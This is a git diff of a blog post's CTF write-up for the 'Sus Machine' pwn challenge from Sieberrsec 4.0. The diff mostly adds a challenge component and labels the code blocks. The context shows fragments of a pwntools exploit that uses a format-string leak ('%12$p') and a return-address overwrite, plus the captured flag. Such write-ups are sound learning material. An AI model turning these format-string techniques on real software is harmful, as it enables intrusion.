@@ -7,17 +7,23 @@ tags:
     - pwn
 ---
 
+import Challenge from "@components/Challenge.vue";
+
 This is a challenge from Sieberrsec 4.0. I thought it was a pretty good
 challenge that taught me how to properly use gdb for pwn.
 
-Description:
-
+<Challenge
+  title="Sus Machine"
+  flag="IRS{7h47_buff3r_15_k1nd4_5u5}"
+  solves={1}
+>
 I built a simple program to simulate Among Us.
 
 - This challenge is quite hard (relative to the others)
 - That's why we're giving prizes to the first person to solve this
 - Server runs libc 2.31 (Dockerfile provided)
 - This is not a heap challenge
+</Challenge>
 
 ---
 
@@ -113,7 +119,7 @@ While experimenting with the binary, I also figured out how to fill up the
 subsequent overflows after the first time we call `printf`, we need 11 more
 characters since "Dummy input" is no longer there.
 
-```py
+```py title="exploit.py"
 # this works only for the first overflow - subsequently, we need to add these 2 lines:
 # p.sendline(b'1')
 # p.sendline(b'a'*10)
@@ -134,7 +140,7 @@ enough the expected value is there.
 
 The below script will leak the value and calculate the address of our target:
 
-```py
+```py title="exploit.py"
     setup_buffer(p)
 
     payload = b"%12$p"
@@ -171,7 +177,7 @@ I also need to trigger the write together with my write address. But since there
 are null bytes at the start of $rip, I'll need to shift the address to the end,
 changing my offset to 9 instead.
 
-```py
+```py title="exploit.py"
     setup_buffer(p)
 
     p.sendline(b'1')
@@ -297,4 +303,3 @@ usr
 $ cat flag
 IRS{7h47_buff3r_15_k1nd4_5u5}
 ```
-
